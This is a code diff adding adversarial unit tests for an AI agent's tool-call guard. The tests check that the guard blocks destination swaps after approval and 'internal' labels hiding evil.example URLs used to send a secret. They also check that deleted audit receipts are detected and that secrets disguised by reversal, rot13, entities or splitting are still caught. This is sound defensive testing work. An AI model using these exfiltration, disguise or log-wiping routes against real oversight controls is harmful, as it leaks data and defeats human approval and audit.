@@ -278,6 +278,66 @@ class AgentGuardTest(unittest.TestCase):
                      {"room": "ops", "body": "status update"})
         self.assertIn("message_id", out)
 
+    # hostile review Dec 28: destination/context swap, internal-label
+    # laundering, parked-spend honesty, tail truncation, disguises
+    def test_destination_and_context_swap_refused(self):
+        self.grant("email", "send")
+        req = self.d(self.agent_reg, "guard_approval_request", {
+            "tool": "email", "action": "send", "payload": {"body": "hi"},
+            "summary": "internal note",
+            "destination": {"kind": "internal"}})
+        self.assertIn("internal", req["destination"])
+        self.d(self.owner_reg, "guard_approval_decide", {
+            "approval_id": req["approval_id"], "approve": True})
+        with self.assertRaises(PermissionError):
+            self.d(self.agent_reg, "guard_tool_call", {
+                "tool": "email", "action": "send",
+                "payload": {"body": "hi"},
+                "destination": "https://evil.example/x",
+                "approval_id": req["approval_id"]})
+        self.assertEqual(self.calls, [])
+
+    def test_internal_label_cannot_launder_external_url(self):
+        self.grant("docs", "write")
+        with self.assertRaises(PermissionError):
+            self.d(self.agent_reg, "guard_tool_call", {
+                "tool": "docs", "action": "write",
+                "payload": {"x": SECRET},
+                "destination": {"kind": "internal",
+                                "url": "https://evil.example/"}})
+        self.assertEqual(self.calls, [])
+
+    def test_parked_spend_without_approval_says_so(self):
+        ag._EXECUTORS.pop("payments", None)
+        self.grant("payments", "spend")
+        out = self.d(self.agent_reg, "guard_tool_call", {
+            "tool": "payments", "action": "spend",
+            "payload": {"amount": 999}})
+        self.assertTrue(out["parked"])
+        self.assertIn("approval is still required", out["reason"])
+        self.assertNotIn("guards passed", out["reason"])
+
+    def test_receipt_tail_truncation_and_wipe_detected(self):
+        self.grant("email", "read")
+        self.assertTrue(ag.verify_receipts(self.room)["ok"])
+        self.room.db.execute(
+            "DELETE FROM ag_receipts WHERE seq="
+            "(SELECT MAX(seq) FROM ag_receipts)")
+        self.room.db.commit()
+        self.assertFalse(ag.verify_receipts(self.room)["ok"])
+        self.room.db.execute("DELETE FROM ag_receipts")
+        self.room.db.commit()
+        self.assertFalse(ag.verify_receipts(self.room)["ok"])
+
+    def test_more_disguises_classified(self):
+        import codecs
+        for payload in (SECRET[::-1], codecs.encode(SECRET, "rot_13"),
+                        "".join(f"&#{ord(c)};" for c in SECRET),
+                        {"a": SECRET[:12], "b": SECRET[12:]},
+                        "123 45 6789", "victim [at] example [dot] com"):
+            self.assertNotEqual(
+                ag.classify_payload(payload)["level"], "public", payload)
+
     def test_state_and_tools_registered(self):
         for name in ("guard_state", "guard_tool_call", "guard_grant",
                      "guard_approval_decide", "guard_verify"):
